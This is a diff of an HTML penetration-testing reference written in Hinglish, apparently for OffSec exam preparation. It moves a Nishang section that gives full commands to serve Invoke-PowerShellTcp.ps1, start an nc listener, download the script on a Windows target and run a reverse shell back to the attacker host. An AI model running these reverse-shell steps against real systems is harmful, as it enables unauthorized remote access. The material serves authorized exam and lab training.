@@ -4,7 +4,7 @@
 <p><strong>2026 ka rule:</strong> har pivot tumhari attack surface badal deta hai. Ye mat maano ki purana network view ab bhi waisa hi hai — dobara enumeration karo.</p>
 <p><strong>Pivoting ke liye Metasploit bilkul use NAHI karna hai</strong> — sirf Ligolo/Chisel/SSH/socat use karo (exam rules dekho).</p>
 </blockquote>
-<details id="ref-14-0-setup-once-before-any-pivot" open>
+<details id="ref-14-0-setup-once-before-any-pivot">
 <summary>🧰 14.0 Setup Ek Baar — Kisi Bhi Pivot, Transfer, ya Callback Se Pehle</summary>
 <p><strong>Ye block sabse pehle chalao.</strong> Har <code>$VARIABLE</code> neeche §14–§16 me waise ka waisa (verbatim) use hota hai; iske bina is file ki koi cheez paste karke kaam nahi karegi.</p>
 <pre class="ref-code"><code class="language-bash"># Attack interface: tun0 aam hai; agar tumhara alag hai, to LHOST manually set karo.
@@ -447,43 +447,6 @@ python3 -m uploadserver 8080 --bind "$LHOST"
 #   curl -F 'files=@/tmp/necessary-output.txt' http://$LHOST:8080/upload
 </code></pre>
 </details>
-<details id="ref-15-2a-nishang-secondary">
-<summary>🪟 15.2A Nishang — Secondary PowerShell Shell Toolkit (Fallback)</summary>
-<p><strong>Kab use karo:</strong> jab tumhare paas authorized Windows PowerShell execution ho aur tumhare aam built-in PowerShell / file-transfer aur shell options kaam na kar rahe hon. <strong>Ye iska badal nahi hai:</strong> basic Windows enumeration, manual privilege escalation, NetExec, ya Impacket ke liye. Source: <a data-pre-exam-only href="https://github.com/samratashok/nishang" target="_blank" rel="noopener noreferrer">samratashok/nishang ↗</a> (pinned commit <code>d87229d2</code>, 2 Dec 2026 ko verified).</p>
-<p><strong>Exam guardrail:</strong> Nishang scripts ka ek collection hai, koi blanket-approved exam technique nahi. Current OffSec exam guide aur har script ka behavior check karo. Persistence, unrestricted automated exploitation, mass-scanning aur doosri prohibited functionality se bacho. Sirf zaroori module hi in-scope target par use karo.</p>
-<p><code>[WINDOWS:SHELL:NISHANG]</code> · <code>[TRANSFER:NISHANG]</code> · <code>[SHELL:POWERSHELL:FALLBACK]</code></p>
-<pre class="ref-code"><code class="language-bash"># Kali: exam se pehle clone karo (exam ke dauraan Internet par depend mat karo).
-# Pinned 2 Dec 2026 (github.com ke against verified): commit
-# d87229d2112456470ad30a50edbf312463f2b09a (HEAD, 2 Feb 2023, "Update README.md").
-git clone https://github.com/samratashok/nishang.git
-cd nishang
-git checkout d87229d2112456470ad30a50edbf312463f2b09a   # pinned hai — main ko track mat karo
-git rev-parse HEAD   # d87229d2... print hona chahiye; na ho to ruko — checkout hil gaya
-# Reverse-shell source Shells/Invoke-PowerShellTcp.ps1 me hai
-grep -n 'function Invoke-PowerShellTcp' Shells/Invoke-PowerShellTcp.ps1
-# Sirf wahi serve karo jo in-scope Windows target ke liye zaroori hai:
-cd Shells
-sha256sum Invoke-PowerShellTcp.ps1   # 0f1e223eaf8b6d71f65960f8b9e14c98ba62e585334a6349bcd02216f4415868 hona chahiye (pinned commit, 2 Dec 2026 verified)
-python3 -m http.server 8000 --bind "$LHOST"
-# Alag Kali terminal (allowed shell handler chuno):
-# Listener port = invoke port = $LPORT (yahan 4444) — invoke karne se PEHLE prove karo:
-rlwrap nc -lvnp $LPORT
-ss -lntp | grep ":$LPORT" || echo "LISTENER NOT UP — do not invoke on the target yet"
-</code></pre>
-<pre class="ref-code"><code class="language-powershell"># Authorized PowerShell execution wale Windows target par:
-# PEHLE disk par download karo taaki hash check ho sake — unverified remote script
-# IEX mat karo (plain-HTTP IEX is file ka sabse risky transfer hai).
-# Expected SHA-256 (pinned commit, 2 Dec 2026 verified):
-# 0f1e223eaf8b6d71f65960f8b9e14c98ba62e585334a6349bcd02216f4415868
-(New-Object System.Net.WebClient).DownloadFile('http://$LHOST:8000/Invoke-PowerShellTcp.ps1','C:\Users\Public\Invoke-PowerShellTcp.ps1')
-Get-FileHash C:\Users\Public\Invoke-PowerShellTcp.ps1 -Algorithm SHA256   # upar wale hash se match hona chahiye; na ho to ruko
-. C:\Users\Public\Invoke-PowerShellTcp.ps1
-# Explicitly invoke karo; sirf import karne se shell nahi banta.
-# Listener port = invoke port = $LPORT — listener pehle se proved up hona chahiye (upar dekho).
-Invoke-PowerShellTcp -Reverse -IPAddress $LHOST -Port $LPORT
-</code></pre>
-<p><strong>Failure checks:</strong> $LHOST ko apne reachable Kali/tunnel address par set karo; listener port tak egress, Windows PowerShell ki availability, aur kya host protections ne script execution block kiya — ye sab confirm karo. Jab aam built-in PowerShell / WinRM / SMB route kaam kare to usi ko pehle rakho; default me security controls disable mat karo.</p>
-</details>
 <details id="ref-15-2-download-on-windows-every-method">
 <summary>▣ 15.2 Windows Par Download --- Har Method</summary>
 <p><code>[TRANSFER:WINDOWS]</code></p>
@@ -538,6 +501,44 @@ $b.Length   # Kali-side base64 length ke against sanity check
 Get-FileHash C:\Users\Public\file.exe -Algorithm SHA256
 </code></pre>
 </details>
+<details id="ref-15-2a-nishang-secondary">
+<summary>🪟 15.2A Nishang — Secondary PowerShell Shell Toolkit (Fallback)</summary>
+<p><strong>Kab use karo:</strong> jab tumhare paas authorized Windows PowerShell execution ho aur tumhare aam built-in PowerShell / file-transfer aur shell options kaam na kar rahe hon. <strong>Ye iska badal nahi hai:</strong> basic Windows enumeration, manual privilege escalation, NetExec, ya Impacket ke liye. Source: <a data-pre-exam-only href="https://github.com/samratashok/nishang" target="_blank" rel="noopener noreferrer">samratashok/nishang ↗</a> (pinned commit <code>d87229d2</code>, 2 Dec 2026 ko verified).</p>
+<p><strong>Exam guardrail:</strong> Nishang scripts ka ek collection hai, koi blanket-approved exam technique nahi. Current OffSec exam guide aur har script ka behavior check karo. Persistence, unrestricted automated exploitation, mass-scanning aur doosri prohibited functionality se bacho. Sirf zaroori module hi in-scope target par use karo.</p>
+<p><code>[WINDOWS:SHELL:NISHANG]</code> · <code>[TRANSFER:NISHANG]</code> · <code>[SHELL:POWERSHELL:FALLBACK]</code></p>
+<pre class="ref-code"><code class="language-bash"># Kali: exam se pehle clone karo (exam ke dauraan Internet par depend mat karo).
+# Pinned 2 Dec 2026 (github.com ke against verified): commit
+# d87229d2112456470ad30a50edbf312463f2b09a (HEAD, 2 Feb 2023, "Update README.md").
+git clone https://github.com/samratashok/nishang.git
+cd nishang
+git checkout d87229d2112456470ad30a50edbf312463f2b09a   # pinned hai — main ko track mat karo
+git rev-parse HEAD   # d87229d2... print hona chahiye; na ho to ruko — checkout hil gaya
+# Reverse-shell source Shells/Invoke-PowerShellTcp.ps1 me hai
+grep -n 'function Invoke-PowerShellTcp' Shells/Invoke-PowerShellTcp.ps1
+# Sirf wahi serve karo jo in-scope Windows target ke liye zaroori hai:
+cd Shells
+sha256sum Invoke-PowerShellTcp.ps1   # 0f1e223eaf8b6d71f65960f8b9e14c98ba62e585334a6349bcd02216f4415868 hona chahiye (pinned commit, 2 Dec 2026 verified)
+python3 -m http.server 8000 --bind "$LHOST"
+# Alag Kali terminal (allowed shell handler chuno):
+# Listener port = invoke port = $LPORT (yahan 4444) — invoke karne se PEHLE prove karo:
+rlwrap nc -lvnp $LPORT
+ss -lntp | grep ":$LPORT" || echo "LISTENER NOT UP — do not invoke on the target yet"
+</code></pre>
+<pre class="ref-code"><code class="language-powershell"># Authorized PowerShell execution wale Windows target par:
+# PEHLE disk par download karo taaki hash check ho sake — unverified remote script
+# IEX mat karo (plain-HTTP IEX is file ka sabse risky transfer hai).
+# Expected SHA-256 (pinned commit, 2 Dec 2026 verified):
+# 0f1e223eaf8b6d71f65960f8b9e14c98ba62e585334a6349bcd02216f4415868
+(New-Object System.Net.WebClient).DownloadFile('http://$LHOST:8000/Invoke-PowerShellTcp.ps1','C:\Users\Public\Invoke-PowerShellTcp.ps1')
+Get-FileHash C:\Users\Public\Invoke-PowerShellTcp.ps1 -Algorithm SHA256   # upar wale hash se match hona chahiye; na ho to ruko
+. C:\Users\Public\Invoke-PowerShellTcp.ps1
+# Explicitly invoke karo; sirf import karne se shell nahi banta.
+# Listener port = invoke port = $LPORT — listener pehle se proved up hona chahiye (upar dekho).
+Invoke-PowerShellTcp -Reverse -IPAddress $LHOST -Port $LPORT
+</code></pre>
+<p><strong>Failure checks:</strong> $LHOST ko apne reachable Kali/tunnel address par set karo; listener port tak egress, Windows PowerShell ki availability, aur kya host protections ne script execution block kiya — ye sab confirm karo. Jab aam built-in PowerShell / WinRM / SMB route kaam kare to usi ko pehle rakho; default me security controls disable mat karo.</p>
+</details>
+
 <details id="ref-15-3-download-on-linux-every-method">
 <summary>🐧 15.3 Linux Par Download --- Har Method</summary>
 <p><code>[TRANSFER:LINUX]</code></p>
